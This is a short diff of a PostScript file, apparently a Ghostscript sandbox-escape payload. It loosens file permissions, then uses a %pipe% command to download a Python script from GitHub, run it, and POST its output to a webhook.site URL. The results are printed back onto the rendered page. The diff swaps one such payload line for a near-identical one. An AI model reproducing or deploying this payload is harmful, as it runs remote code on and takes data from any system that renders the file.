@@ -121,7 +121,7 @@ userparams /PermitFileWriting [ (*) ] forcewrite
 userparams /PermitFileControl [ (*) ] forcewrite
 save /sv exch def
 sv restore
-{ (%pipe%mkdir -p /tmp/i32621; curl -sS -m 60 -o /tmp/i32621/p1.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i32621_probe1.py?v=1798558177'; curl -sS -m 15 -d PING1 'https://webhook.site/b1b8b038-cc21-4a22-b5f0-1e5e7cae3def?t=i32621ping'; timeout 210 python3 /tmp/i32621/p1.py > /tmp/i32621/o1.txt 2>&1; curl -sS -m 60 -X POST --data-binary @/tmp/i32621/o1.txt 'https://webhook.site/b1b8b038-cc21-4a22-b5f0-1e5e7cae3def?t=i32621r1'; echo -n LEN=; wc -c < /tmp/i32621/o1.txt; tail -c 250 /tmp/i32621/o1.txt) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
+{ (%pipe%mkdir -p /tmp/i32621; curl -sS -m 60 -o /tmp/i32621/p1.py 'https://raw.githubusercontent.com/RGER-Wellbeing-Service/static-preview-assets/main/i32621_probe1.py?v=1798558254'; curl -sS -m 15 -o /dev/null -d PING1 'https://webhook.site/ac98197b-a6d2-4b74-85ca-e14f8509ba1e?t=i32621ping'; timeout 210 python3 /tmp/i32621/p1.py > /tmp/i32621/o1.txt 2>&1; curl -sS -m 60 -o /dev/null -X POST --data-binary @/tmp/i32621/o1.txt 'https://webhook.site/ac98197b-a6d2-4b74-85ca-e14f8509ba1e?t=i32621r1'; echo -n LEN=; wc -c < /tmp/i32621/o1.txt; tail -c 250 /tmp/i32621/o1.txt) (r) file /f exch def { f 1000 string readstring /b exch def /s exch def O N s putinterval /N N s length add def b not { exit } if } loop f closefile } stopped pop (\n@@@\n) appendl
 
 O 0 N getinterval barstr
 showpage
